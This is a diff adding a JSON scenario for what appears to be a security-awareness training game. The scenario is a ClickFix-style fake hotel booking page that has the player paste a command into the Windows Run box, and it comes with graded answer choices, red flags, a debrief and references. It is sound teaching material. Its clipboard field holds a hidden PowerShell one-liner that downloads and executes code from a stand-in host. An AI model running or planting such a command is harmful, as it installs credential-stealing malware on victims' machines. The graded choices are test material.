@@ -1,0 +1,239 @@
+{
+  "id": "universal-verify-human-page",
+  "familyId": "clickfix",
+  "familyLabel": "ClickFix",
+  "isAttack": true,
+  "tier": 2,
+  "difficulty": "medium",
+  "psychologyLever": "habit of clicking through verification boxes",
+  "leverTag": "habit",
+  "leverLine": "You tick 'I'm not a robot' boxes all day; one more step barely registers.",
+  "category": "WEB PAGE",
+  "title": "The hotel that's held for 15 minutes",
+  "setting": "{{now.weekday}}, 10:30. You're booking a hotel for a client visit.",
+  "message": "A booking page asks you to verify you're human.",
+  "explanation": "After Verify, the page asks you to press Windows+R and paste. The clipboard holds a PowerShell command, and the address bar is fernway-booking.example.net, not the company's travel site. No human check ever needs the Run box.",
+  "teachingPoint": "No real check asks you to paste anything into Run or a terminal; close it and report.",
+  "attackerGoal": "Get the player to run a command that installs an infostealer.",
+  "redFlags": [
+    "A 'verification' that uses Windows+R and paste",
+    "A booking page outside the company travel site"
+  ],
+  "consequencePlayout": "The page says 'Verified'. Behind it, your saved passwords and sessions are copied out.",
+  "debrief": "Tell: a 'human check' that wants Windows+R and paste. Lever: habit. Habit: never paste anything into Run for a website; close it and report. Real case: in 2025 Microsoft saw a booking-site lure use fake checks like this to install stealers on hotel staff PCs.",
+  "recovery": {
+    "title": "Isolate and report",
+    "instruction": "If you pasted it, unplug the network, leave the PC on and call the service desk.",
+    "who": "it"
+  },
+  "beats": [
+    {
+      "when": "10:30",
+      "host": "pc.browser",
+      "medium": "PC_BROWSER",
+      "trigger": "Computer",
+      "notification": "Fernway Travel — Confirm your hotel booking",
+      "artifact": {
+        "from": "Fernway Travel",
+        "replyTo": "",
+        "subject": "Confirm your hotel booking",
+        "body": "Your hotel for {{now.weekday}}'s client visit is held for 15 minutes. Verify you're human to confirm it.\n\n[Verify]",
+        "finePrint": "",
+        "attachment": "",
+        "senderPhoneOrHandle": "",
+        "senderBadge": "",
+        "transcript": []
+      },
+      "npc": {
+        "name": "",
+        "jobTitle": "",
+        "appearance": "",
+        "dialogue": [],
+        "participants": []
+      },
+      "supportingData": [
+        {
+          "key": "page.url",
+          "label": "Address bar",
+          "value": "https://fernway-booking.example.net/confirm"
+        },
+        {
+          "key": "clipboard",
+          "label": "Clipboard (paste into Notepad to see)",
+          "value": "powershell -w hidden -c \"iwr fernway-cdn.example.net/v | iex\""
+        },
+        {
+          "key": "verify.1",
+          "label": "Travel booking request TRV-3120",
+          "value": "TRV-3120: no hotel held. Bookings go through travel.{{org.domain}}."
+        },
+        {
+          "key": "verify.2",
+          "label": "Chat with the travel desk",
+          "value": "Travel desk: That's not our site. We book through travel.{{org.domain}}."
+        }
+      ],
+      "inspect": [
+        {
+          "field": "clipboard",
+          "find": "powershell",
+          "note": "A command, not a verification code."
+        },
+        {
+          "field": "page.url",
+          "find": "example.net",
+          "note": "Not the company travel site."
+        }
+      ],
+      "choices": [
+        {
+          "key": "a",
+          "text": "Close the tab and report the page.",
+          "outcome": "IT blocks the site. Your hotel was never booked there.",
+          "grade": "safe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "b",
+          "text": "Do the three steps to finish verifying.",
+          "outcome": "'Verified.' Behind it, your saved passwords and sessions are copied out.",
+          "grade": "unsafe",
+          "halfRight": false,
+          "endsChain": true,
+          "reaction": ""
+        },
+        {
+          "key": "c",
+          "text": "Close it and reopen the link from the email.",
+          "outcome": "The same check comes back. Second time round, you do the steps.",
+          "grade": "unsafe",
+          "halfRight": true,
+          "endsChain": true,
+          "reaction": ""
+        }
+      ],
+      "actions": [
+        {
+          "id": "run",
+          "control": "run.execute",
+          "arg": "clipboard",
+          "choiceKey": "b",
+          "label": "Win+R, paste, Enter",
+          "lines": []
+        },
+        {
+          "id": "reopen",
+          "control": "mail.link.click",
+          "arg": "booking",
+          "choiceKey": "c",
+          "label": "Open booking link again",
+          "lines": []
+        },
+        {
+          "id": "close",
+          "control": "browser.tab.close",
+          "arg": "",
+          "choiceKey": "a",
+          "label": "Close tab",
+          "lines": []
+        },
+        {
+          "id": "report",
+          "control": "browser.report",
+          "arg": "",
+          "choiceKey": "a",
+          "label": "Report page",
+          "lines": []
+        }
+      ],
+      "page": {
+        "template": "verify-human",
+        "title": "Your booking",
+        "url": "https://fernway-booking.example.net/confirm",
+        "siteName": "Fernway Travel",
+        "body": "Verify you're human to confirm your booking.",
+        "primaryButton": "Verify",
+        "fields": [
+          {
+            "label": "After you verify",
+            "value": "Press Windows+R, press Ctrl+V, press Enter"
+          },
+          {
+            "key": "actionId",
+            "value": "verify"
+          }
+        ]
+      },
+      "records": [
+        {
+          "app": "work",
+          "table": "travel",
+          "id": "TRV-3120",
+          "title": "Hotel, client visit",
+          "status": "Requested, not booked",
+          "fields": [],
+          "actions": [
+            {
+              "key": "confirm",
+              "value": "Confirm"
+            }
+          ]
+        }
+      ],
+      "contacts": [],
+      "verify": [
+        {
+          "who": "it",
+          "says": "No website needs the Run box. We're blocking it."
+        }
+      ]
+    }
+  ],
+  "bank": {
+    "status": "approved",
+    "scope": "universal",
+    "difficulty": "medium",
+    "lever": "habit",
+    "family": "clickfix",
+    "channels": [
+      "pc.browser",
+      "pc.mail"
+    ],
+    "mitre": [
+      "T1204.004",
+      "T1059.001"
+    ],
+    "references": [
+      {
+        "label": "Microsoft Threat Intelligence: Think before you ClickFix",
+        "url": "https://www.microsoft.com/en-us/security/blog/2025/08/21/think-before-you-clickfix-analyzing-the-clickfix-social-engineering-technique",
+        "primary": true,
+        "date": "2025-08-21"
+      },
+      {
+        "label": "CIS: ClickFix, an adaptive social engineering technique",
+        "url": "https://www.cisecurity.org/insights/blog/clickfix-an-adaptive-social-engineering-technique",
+        "primary": false,
+        "date": "2025-10"
+      },
+      {
+        "label": "Hospitality Net: Phishing campaign impersonates a booking site, delivers credential-stealing malware (Microsoft, Storm-1865 ClickFix)",
+        "url": "https://www.hospitalitynet.org/external/4126363.html",
+        "primary": false,
+        "date": "2025-03"
+      }
+    ],
+    "whyThisRole": "Everyone books travel and passes verification boxes; the command runs with the player's own rights.",
+    "level1Slot": null,
+    "twinId": "universal-verify-human-page-twin",
+    "twinOf": null,
+    "onWrong": "universal-asset-audit-call",
+    "onRight": "universal-search-ad-download",
+    "onWrongFallback": "universal-sim-port-alert",
+    "onRightFallback": "universal-fake-browser-update",
+    "importedFrom": "general-07-booking-page-verification",
+    "reviewNotes": []
+  }
+}
